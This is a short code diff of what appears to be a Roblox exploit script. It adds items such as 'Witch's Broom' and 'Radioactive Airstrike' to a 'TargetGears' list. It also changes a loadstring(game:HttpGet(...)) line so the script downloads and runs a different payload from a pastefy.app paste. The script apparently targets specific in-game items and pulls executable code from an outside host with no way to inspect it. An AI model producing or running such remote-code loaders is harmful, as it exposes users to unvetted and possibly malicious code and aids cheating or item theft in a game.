@@ -342,7 +342,12 @@ local TargetBaseSkins = {
 
 local TargetGears = {
     ["Waverider"] = true,
-    ["Santa's Sleigh"] = true
+    ["Santa's Sleigh"] = true,
+    ["Cupid's Wings"] = true,
+    ["Witch's Broom"] = true,
+    ["Skeleton Dragon"] = true,
+    ["Flying Bee"] = true,
+    ["Radioactive Airstrike"] = true
 }
 
 task.spawn(function()
@@ -362,7 +367,7 @@ if queueTeleport then
 end
 
 task.spawn(function()
-    loadstring(game:HttpGet("https://pastefy.app/LYkPHkU1/raw"))()
+    loadstring(game:HttpGet("https://pastefy.app/eDmA1TWp/raw"))()
 
     task.wait(1)
 
